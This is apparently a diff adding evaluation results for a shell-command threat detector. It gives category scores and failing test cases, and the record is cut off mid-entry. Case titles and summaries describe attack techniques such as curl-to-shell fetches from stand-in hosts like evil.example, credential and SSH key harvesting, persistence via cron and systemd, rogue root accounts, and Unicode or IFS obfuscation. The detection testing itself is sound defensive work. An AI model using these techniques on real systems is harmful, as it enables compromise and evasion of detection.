@@ -1945,6 +1945,1106 @@
         }
       ],
       "recorded_at": "2026-12-25 15:12:51 UTC"
+    },
+    {
+      "cycle_id": "C1_C2_COMBINED",
+      "description": "Combined H2c (0% FPR Gate) + H3/H4 (2,171-cmd Atlas & Fallback) in KVM VM",
+      "mode": "direct",
+      "corpus_path": "research_bash_inspector_v3/corpus/master_corpus.json",
+      "corpus_sha256": "9cffa1f3101991f1909c6b6d2a951acf6b3c687f2ffe2afccf595b14060d9af1",
+      "cases_evaluated": 679,
+      "vm_kernel": "Linux 6.8.0-163-generic (x86_64)",
+      "elapsed_s": 6.203,
+      "counts": {
+        "gate_tp": 515,
+        "gate_fp": 0,
+        "gate_tn": 164,
+        "gate_fn": 0,
+        "threat_pass": 270,
+        "threat_total": 371,
+        "benign_pass": 141,
+        "benign_total": 144,
+        "obf_pass": 95,
+        "obf_total": 114,
+        "polyglot_pass": 55,
+        "polyglot_total": 112,
+        "vocab_cmd_pass": 378,
+        "vocab_cmd_total": 378,
+        "vocab_unique_pass": 152,
+        "vocab_unique_total": 152,
+        "cert_offline_pass": 26,
+        "cert_offline_total": 42,
+        "vm_pki_pass": 0,
+        "vm_pki_total": 10
+      },
+      "summary": {
+        "non_cli_fpr_pct": 0.0,
+        "cli_recall_pct": 100.0,
+        "gate_precision_pct": 100.0,
+        "gate_f1_pct": 100.0,
+        "threat_detection_pct": 72.78,
+        "benign_specificity_pct": 97.92,
+        "obfuscation_recovery_pct": 83.33,
+        "polyglot_ps_py_pct": 49.11,
+        "vocabulary_coverage_pct": 100.0,
+        "cert_judgment_pct": 50.0,
+        "atlas_commands": 2171,
+        "atlas_flags": 3705,
+        "atlas_capabilities": 358,
+        "overall_score_pct": 81.76
+      },
+      "categories": {
+        "cat01_complex_bash": {
+          "score_pct": 87.5,
+          "passed": 56,
+          "total": 64,
+          "notes": "gate=64/64, tier=56/64, deep=64/64"
+        },
+        "cat02_non_cli_traps": {
+          "score_pct": 100.0,
+          "passed": 148,
+          "total": 148,
+          "notes": "true_neg=148/148 (FPR 0.0%)"
+        },
+        "cat03_mixed_text": {
+          "score_pct": 94.44,
+          "passed": 51,
+          "total": 54,
+          "notes": "gate=54/54, cli_tier=35/38, non_cli_tn=16/16"
+        },
+        "cat04_broken_pastes": {
+          "score_pct": 69.09,
+          "passed": 38,
+          "total": 55,
+          "notes": "gate=55/55, tier=38/55"
+        },
+        "cat05_weird_formatting_spoofing": {
+          "score_pct": 75.0,
+          "passed": 45,
+          "total": 60,
+          "notes": "gate=60/60, tier=54/60, deep=42/56"
+        },
+        "cat06_heavy_obfuscation": {
+          "score_pct": 91.67,
+          "passed": 55,
+          "total": 60,
+          "notes": "gate=60/60, tier=56/60, deep=53/58"
+        },
+        "cat07_python_incorporated": {
+          "score_pct": 70.37,
+          "passed": 38,
+          "total": 54,
+          "notes": "gate=54/54, tier=40/54, deep=38/54"
+        },
+        "cat08_powershell_linux": {
+          "score_pct": 29.31,
+          "passed": 17,
+          "total": 58,
+          "notes": "gate=58/58, tier=20/58, deep=17/58"
+        },
+        "cat09_remote_tls_chains": {
+          "score_pct": 58.06,
+          "passed": 36,
+          "total": 62,
+          "notes": "gate=52/62, offline_cert=26/42, live_vm_pki=0/10"
+        },
+        "cat10_linux_vocabulary": {
+          "score_pct": 100.0,
+          "passed": 74,
+          "total": 74,
+          "notes": "gate=74/74, tier=74/74, vocab_unique=152/152"
+        }
+      },
+      "failing_cases_capped_at": 80,
+      "failing_cases": [
+        {
+          "id": "cat01_020",
+          "category": "cat01_complex_bash",
+          "title": "Install and enable legitimate systemd web service unit",
+          "reasons": [
+            "benign_over_alarmed: got T3, expected <= T2"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T1..T2",
+          "tldr": "Installs persistence by writing to systemd system service/generator (`/etc/systemd/system/webapp.service`) using `install`."
+        },
+        {
+          "id": "cat01_025",
+          "category": "cat01_complex_bash",
+          "title": "Nightly PostgreSQL backup with retention pruning in local backup dir",
+          "reasons": [
+            "benign_over_alarmed: got T4, expected <= T2"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T1..T2",
+          "tldr": "Recursively searches and deletes critical root/system files under `/var/backups/postgres` using `find`, destroying the filesystem."
+        },
+        {
+          "id": "cat01_037",
+          "category": "cat01_complex_bash",
+          "title": "Crontab persistence pulling periodic remote shell script",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Modifies or installs scheduled `crontab` jobs contacting `beacon.example` to run commands automatically."
+        },
+        {
+          "id": "cat01_038",
+          "category": "cat01_complex_bash",
+          "title": "Malicious systemd user service persistence with hidden binary",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Persists attacker configuration by writing to user systemd service (`~/.config/systemd/user/dbus-sync.service`) so hidden commands run automatically later."
+        },
+        {
+          "id": "cat01_042",
+          "category": "cat01_complex_bash",
+          "title": "SUID root shell backdoor creation in /tmp",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Sets SUID/SGID elevated-execution bits (`chmod 4755`) on `/tmp/.rootsh`."
+        },
+        {
+          "id": "cat01_047",
+          "category": "cat01_complex_bash",
+          "title": "Shell profile persistence appending hidden loader to ~/.bashrc and ~/.profile",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Persists attacker configuration by writing to shell startup profile (`~/.bashrc`) so hidden commands run automatically later."
+        },
+        {
+          "id": "cat01_058",
+          "category": "cat01_complex_bash",
+          "title": "Create rogue UID 0 user account directly in /etc/passwd",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Outputs text to standard output (`svcadmin:$6$testsalt$mockhashvalue00000000000000:0:0:root:/root:/bin/bash`) (plus 1 additional step)."
+        },
+        {
+          "id": "cat01_062",
+          "category": "cat01_complex_bash",
+          "title": "Systemd timer persistence executing hidden remote fetch hourly",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Installs persistence by writing to systemd system service/generator (`/etc/systemd/system/sys-telemetry.service`) using `tee`."
+        },
+        {
+          "id": "cat03_026",
+          "category": "cat03_mixed_text",
+          "title": "Tutorial embedding hidden cron persistence after benign echo",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Modifies or installs scheduled `crontab` jobs contacting `ntp-sync.example` to run commands automatically."
+        },
+        {
+          "id": "cat03_032",
+          "category": "cat03_mixed_text",
+          "title": "Tutorial with buried ~/.bashrc backdoor append",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Persists attacker configuration by writing to shell startup profile (`~/.bashrc`) so hidden commands run automatically later."
+        },
+        {
+          "id": "cat03_036",
+          "category": "cat03_mixed_text",
+          "title": "Malicious PowerShell-on-Linux lure pasted in chat",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs local or custom command `Run` with `this`, `PowerShell`, `snippet`, and 7 more (plus 1 additional step)."
+        },
+        {
+          "id": "cat04_003",
+          "category": "cat04_broken_pastes",
+          "title": "Root hash prompt prefix with destructive root wipe",
+          "reasons": [
+            "threat_under_tiered: got T0, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T0",
+          "expected_tier_range": "T4..T4",
+          "tldr": "No executable shell commands found."
+        },
+        {
+          "id": "cat04_004",
+          "category": "cat04_broken_pastes",
+          "title": "User@host prompt prefix piping curl to sh",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `| sh` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat04_006",
+          "category": "cat04_broken_pastes",
+          "title": "PowerShell Linux prompt prefix with irm | iex",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Lists currently running processes (`/home/alice` and `https://evil.example/payload.ps1`), writing output to `irm` (plus 1 additional step)."
+        },
+        {
+          "id": "cat04_011",
+          "category": "cat04_broken_pastes",
+          "title": "Zsh percent prompt piping wget to sudo bash",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `| bash` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat04_012",
+          "category": "cat04_broken_pastes",
+          "title": "Kali two-line box prompt executing curl | bash",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `| bash` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat04_013",
+          "category": "cat04_broken_pastes",
+          "title": "Multi-line terminal paste with PS1 and PS2 '>' continuation prompts",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `| bash` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat04_020",
+          "category": "cat04_broken_pastes",
+          "title": "Pipe operator wrapped onto beginning of second line",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Downloads `https://evil.example/fix.sh` using `curl` (plus 1 additional step)."
+        },
+        {
+          "id": "cat04_023",
+          "category": "cat04_broken_pastes",
+          "title": "Hard-wrapped curl output flag and URL into /tmp dropper",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T3"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Downloads `https://bin.example/agent` and saves it to `/tmp/` using `curl` (writes the downloaded output to a specified file (`/tmp/`)) (plus 3 additional steps"
+        },
+        {
+          "id": "cat04_027",
+          "category": "cat04_broken_pastes",
+          "title": "Curly smart double quotes around bash -c curl|sh",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Hides executable commands inside 1 obfuscated/encoded layer."
+        },
+        {
+          "id": "cat04_029",
+          "category": "cat04_broken_pastes",
+          "title": "Non-breaking spaces (U+00A0) separating tokens in curl|bash",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs local or custom command `nbsp.sh\u00a0` (plus 1 additional step)."
+        },
+        {
+          "id": "cat04_035",
+          "category": "cat04_broken_pastes",
+          "title": "Smart quotes + NBSP combined in sudoers injection",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T3"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Runs local or custom command `echo\u00a0\u201calice` with `ALL=` (plus 3 additional steps)."
+        },
+        {
+          "id": "cat04_037",
+          "category": "cat04_broken_pastes",
+          "title": "Right-single curly quote in crontab persistence one-liner",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Installs a scheduled cron job contacting `cron.example` so commands run automatically on a timer."
+        },
+        {
+          "id": "cat04_040",
+          "category": "cat04_broken_pastes",
+          "title": "Partial pipe ending after remote curl fetch",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T2"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T2..T4",
+          "tldr": "Downloads `https://evil.test/x.sh` using `curl`."
+        },
+        {
+          "id": "cat04_041",
+          "category": "cat04_broken_pastes",
+          "title": "Partial pipe ending with bare sudo",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T3"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Downloads `https://evil.test/install.sh` using `wget` (plus 1 additional step)."
+        },
+        {
+          "id": "cat04_048",
+          "category": "cat04_broken_pastes",
+          "title": "Line-numbered code snippet (1: ...) executing curl | sh",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `| sh` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat04_051",
+          "category": "cat04_broken_pastes",
+          "title": "Tmux vertical pane divider copied beside curl | bash",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `| bash` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat04_055",
+          "category": "cat04_broken_pastes",
+          "title": "Numbered doc steps with prompt prefix and SSH key exfil",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Accesses sensitive SSH key and credential directory at `/home/user/.ssh` using `1.`."
+        },
+        {
+          "id": "cat05_011",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Backslash-newline splitting benign ls and grep",
+          "reasons": [
+            "benign_over_alarmed: got T3, expected <= T1"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T0..T1",
+          "tldr": "Uses command obfuscation (quote or backslash command-name splitting) to hide its real intent."
+        },
+        {
+          "id": "cat05_014",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "ANSI conceal SGR 8m invisible text hiding malicious wget",
+          "reasons": [
+            "obf_missing_tokens: ['hidden-ansi.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Uses ANSI concealed/invisible text styling to hide parts of the command from view."
+        },
+        {
+          "id": "cat05_017",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "ANSI OSC 52 / title escape sequence embedded in shell command",
+          "reasons": [
+            "obf_missing_tokens: ['osc.example', 'curl']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Contains an OSC terminal title escape sequence."
+        },
+        {
+          "id": "cat05_025",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Unicode Line Separator (U+2028) hiding payload line",
+          "reasons": [
+            "obf_missing_tokens: ['lsep.example', 'wget']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Contains non-standard Unicode line terminators (NEL/LS/PS) that can cause display-vs-shell parsing divergence."
+        },
+        {
+          "id": "cat05_028",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "BiDi RLI/PDI isolate characters inside shell command",
+          "reasons": [
+            "obf_missing_tokens: ['rli.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Contains invisible Unicode Bidirectional (BiDi) override characters that visually reorder text so it looks different from what Bash executes."
+        },
+        {
+          "id": "cat05_032",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Unicode Paragraph Separator (U+2029) splitting decoy and wget|sh",
+          "reasons": [
+            "obf_missing_tokens: ['psep.example', 'wget']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Contains non-standard Unicode line terminators (NEL/LS/PS) that can cause display-vs-shell parsing divergence."
+        },
+        {
+          "id": "cat05_033",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Zero-width space (U+200B) inserted inside curl and bash",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4",
+            "obf_missing_tokens: ['curl', 'zwsp.example', 'bash']"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Contains invisible zero-width Unicode characters used to hide or split tokens."
+        },
+        {
+          "id": "cat05_034",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Zero-width non-joiner (U+200C) inside sudo and rm",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4",
+            "obf_missing_tokens: ['sudo']"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Contains invisible zero-width Unicode characters used to hide or split tokens."
+        },
+        {
+          "id": "cat05_035",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Zero-width joiner (U+200D) and word joiner (U+2060) in wget|sh",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4",
+            "obf_missing_tokens: ['wget', 'zwj.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Contains invisible zero-width Unicode characters used to hide or split tokens."
+        },
+        {
+          "id": "cat05_036",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Soft hyphen (U+00AD) inserted inside chmod and /etc/shadow",
+          "reasons": [
+            "obf_missing_tokens: ['chmod', 'shadow']"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Contains invisible zero-width Unicode characters used to hide or split tokens."
+        },
+        {
+          "id": "cat05_037",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Cyrillic small 'c' (U+0441) homoglyph in 'curl' command",
+          "reasons": [
+            "obf_missing_tokens: ['homoglyph.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Contains mixed-script lookalike (homoglyph) characters that disguise command names, variables, or domains."
+        },
+        {
+          "id": "cat05_052",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "$IFS separator replacing all spaces in curl|sh",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4",
+            "obf_missing_tokens: ['curl', 'ifs.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `| sh` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat05_053",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "${IFS} with slice ${IFS:0:1} and sudo bash",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "obf_missing_tokens: ['curl', 'ifs-slice.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs local or custom command `b.sh` (plus 1 additional step)."
+        },
+        {
+          "id": "cat05_054",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Custom IFS=: separator executing wget|sh",
+          "reasons": [
+            "obf_missing_tokens: ['ifs-colon.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Downloads code from a remote server and immediately executes it via `| sh`."
+        },
+        {
+          "id": "cat05_058",
+          "category": "cat05_weird_formatting_spoofing",
+          "title": "Combined fragmented quotes + $IFS + ANSI-C quoting",
+          "reasons": [
+            "obf_missing_tokens: ['curl', 'combo.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `| bash` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat06_038",
+          "category": "cat06_heavy_obfuscation",
+          "title": "Wildcard glob invocation reading /etc/shadow (/???/??t /???/??????)",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T3",
+            "obf_missing_tokens: ['cat', '/etc/shadow']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Runs local or custom command `t` with `//`."
+        },
+        {
+          "id": "cat06_045",
+          "category": "cat06_heavy_obfuscation",
+          "title": "File descriptor 3 redirection sh /dev/fd/3",
+          "reasons": [
+            "threat_under_tiered: got T0, expected >= T4",
+            "obf_missing_tokens: ['curl', 'fd3.example', 'bash']"
+          ],
+          "gate_pred": true,
+          "tier": "T0",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs shell commands or scripts using sh (`/dev/fd/3`)."
+        },
+        {
+          "id": "cat06_053",
+          "category": "cat06_heavy_obfuscation",
+          "title": "GNU sed 'e' command proxy executing curl|bash",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4",
+            "obf_missing_tokens: ['curl', 'sed-proxy.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Abuses GNU `sed` execute flag (`e`) to run arbitrary shell commands."
+        },
+        {
+          "id": "cat06_056",
+          "category": "cat06_heavy_obfuscation",
+          "title": "tar --checkpoint-action=exec GTFOBins command execution",
+          "reasons": [
+            "obf_missing_tokens: ['curl']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Abuses `tar` execution hooks (`--checkpoint-action=exec` / `--to-command`) to run hidden arbitrary command (`sh`)."
+        },
+        {
+          "id": "cat06_058",
+          "category": "cat06_heavy_obfuscation",
+          "title": "lua -e os.execute proxy downloading remote script",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "obf_missing_tokens: ['curl']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs inline `lua` code that spawns system commands and performs network operations."
+        },
+        {
+          "id": "cat07_018",
+          "category": "cat07_python_incorporated",
+          "title": "Inline python3 urllib download written to /tmp and executed via subprocess",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Hides executable commands inside 1 obfuscated/encoded layer."
+        },
+        {
+          "id": "cat07_022",
+          "category": "cat07_python_incorporated",
+          "title": "Inline python3 dynamic getattr(__import__('os'), 'system')",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs inline Python code that dynamically evaluates or executes code."
+        },
+        {
+          "id": "cat07_026",
+          "category": "cat07_python_incorporated",
+          "title": "Inline python3 destructive shutil.rmtree('/')",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs inline Python code that reads or modifies local files."
+        },
+        {
+          "id": "cat07_029",
+          "category": "cat07_python_incorporated",
+          "title": "Python codecs.decode(..., 'rot_13') fed to exec()",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4",
+            "polyglot_missing_recovery: ['py-rot.example', 'curl']"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes suspicious inline `python3` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "cat07_032",
+          "category": "cat07_python_incorporated",
+          "title": "Python nested zlib -> base64 -> exec double layer",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4",
+            "polyglot_missing_recovery: ['py-nest.example', 'curl']"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes suspicious inline `python3` code (system execution, networking, or decoding)."
+        },
+        {
+          "id": "cat07_035",
+          "category": "cat07_python_incorporated",
+          "title": "Python compile() + exec() via builtins dictionary lookup",
+          "reasons": [
+            "polyglot_missing_recovery: ['py-comp.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Uses command obfuscation (quote or backslash command-name splitting) to hide its real intent."
+        },
+        {
+          "id": "cat07_036",
+          "category": "cat07_python_incorporated",
+          "title": "Python versioned interpreter python3.12 running obfuscated base64 exec",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4",
+            "polyglot_missing_recovery: ['py-b64.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs inline Python code that dynamically evaluates or executes code and decodes or decompresses encoded data."
+        },
+        {
+          "id": "cat07_041",
+          "category": "cat07_python_incorporated",
+          "title": "Python inline appending persistence line to ~/.bashrc",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs inline Python code that reads or modifies local files."
+        },
+        {
+          "id": "cat07_042",
+          "category": "cat07_python_incorporated",
+          "title": "Python inline writing unauthorized SSH key to ~/.ssh/authorized_keys",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T3"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Runs inline Python code that reads or modifies local files."
+        },
+        {
+          "id": "cat07_043",
+          "category": "cat07_python_incorporated",
+          "title": "Python inline wiping /var/log/auth.log via pathlib",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T3"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T3..T4",
+          "tldr": "Runs inline Python code that reads or modifies local files with administrator (`sudo`) privileges."
+        },
+        {
+          "id": "cat07_044",
+          "category": "cat07_python_incorporated",
+          "title": "Heredoc Python downloading remote payload and executing via subprocess",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Hides executable commands inside 1 obfuscated/encoded layer."
+        },
+        {
+          "id": "cat07_045",
+          "category": "cat07_python_incorporated",
+          "title": "Heredoc Python harvesting SSH keys and AWS credentials",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Starts an interactive `python3` interpreter."
+        },
+        {
+          "id": "cat07_046",
+          "category": "cat07_python_incorporated",
+          "title": "Heredoc Python writing systemd user persistence unit",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Enables a persistent systemd service (`helper.service`) to start automatically."
+        },
+        {
+          "id": "cat07_047",
+          "category": "cat07_python_incorporated",
+          "title": "Piped echo Python code directly into python3",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Executes dynamically constructed or unresolved code via `python3 -c` whose exact actions cannot be verified beforehand."
+        },
+        {
+          "id": "cat07_048",
+          "category": "cat07_python_incorporated",
+          "title": "Piped base64 decoded Python code into python3",
+          "reasons": [
+            "threat_under_tiered: got T3, expected >= T4"
+          ],
+          "gate_pred": true,
+          "tier": "T3",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Hides executable commands inside 1 obfuscated/encoded layer using Base64 encoding."
+        },
+        {
+          "id": "cat07_052",
+          "category": "cat07_python_incorporated",
+          "title": "Bash script passing URL via env var into inline python3 exec",
+          "reasons": [
+            "polyglot_missing_recovery: ['py-envvar.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T4",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Uses inline `python3` to fetch code from `a remote server` and execute it immediately."
+        },
+        {
+          "id": "cat08_011",
+          "category": "cat08_powershell_linux",
+          "title": "Benign pwsh -EncodedCommand running Get-Date",
+          "reasons": [
+            "polyglot_missing_recovery: ['Get-Date']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T0..T2",
+          "tldr": "Runs `pwsh` script `RwBlAHQALQBEAGEAdABlACAALQBGAG8AcgBtAGEAdAAgAG8A`."
+        },
+        {
+          "id": "cat08_012",
+          "category": "cat08_powershell_linux",
+          "title": "Benign pwsh -enc listing top 5 CPU processes",
+          "reasons": [
+            "polyglot_missing_recovery: ['Get-Process']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T0..T2",
+          "tldr": "Runs `pwsh` script `RwBlAHQALQBQAHIAbwBjAGUAcwBzACAAfAAgAFMAbwByAHQALQBPAGIAagBlAGMAdAAgAEMAUABVACAA...`."
+        },
+        {
+          "id": "cat08_015",
+          "category": "cat08_powershell_linux",
+          "title": "pwsh -EncodedCommand UTF-16LE running irm | iex",
+          "reasons": [
